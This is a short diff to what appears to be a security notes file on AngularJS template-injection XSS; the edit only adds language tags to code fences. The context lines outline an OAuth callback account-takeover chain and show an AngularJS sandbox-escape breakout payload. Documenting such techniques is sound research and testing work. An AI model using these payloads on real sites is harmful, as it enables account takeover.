@@ -112,7 +112,7 @@ from `'self'`:
 
 **Weaponized OAuth callback ATO chain:**
 
-```
+```text
 1. Craft link initiating OAuth flow on target.example.com
 2. Include XSS payload in error_description param
 3. Victim clicks: https://target.example.com/oauth/callback?error=access_denied&error_description=<ANGULARJS-XSS-PAYLOAD>
@@ -145,7 +145,7 @@ outside, `{{...}}` evaluated by Angular template engine.
 
 **Script context breakout payload:**
 
-```
+```text
 "'><script src=x></script>{{constructor.constructor('alert(document.domain)')()}}
 ```
 
@@ -173,7 +173,7 @@ outside, `{{...}}` evaluated by Angular template engine.
 
 **Other script types subject to same rule:**
 
-```
+```html
 <script type="application/json">    ← most common in data APIs
 <script type="application/ld+json"> ← structured data / SEO
 <script type="text/template">       ← client-side template libraries
